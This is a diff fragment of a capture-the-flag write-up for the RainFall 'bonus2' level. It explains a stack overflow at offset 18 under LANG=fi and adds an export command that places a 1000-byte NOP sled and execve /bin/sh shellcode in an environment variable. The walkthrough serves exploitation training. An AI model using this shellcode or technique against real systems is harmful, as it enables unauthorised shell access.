@@ -130,7 +130,13 @@ undefined4 main(char **argv, char **envp)
 }
 ```
 
+The program takes 2 arguments as input and depends on the `LANG` environment, it will output accordingly. We found that can we overflow and segfault the program if the second argument is long enough. So we used the pattern generator and found the offset at 18 in the argument with `LANG=fi`.
+
+That means we can overwrite the EIP, so we decide to return to shellcode in the environment similar to last exercise, but for some reason, the address that the program take is a bit randomize, so we create a big NOP sledge.
+
 ```shell
+export A=$(python -c "print '\x90'*1000 + '\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x
+89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'")
 bonus2@RainFall:~$ /tmp/a.out
 Argument vector:
  0: 0xbffff4f7 /tmp/a.out
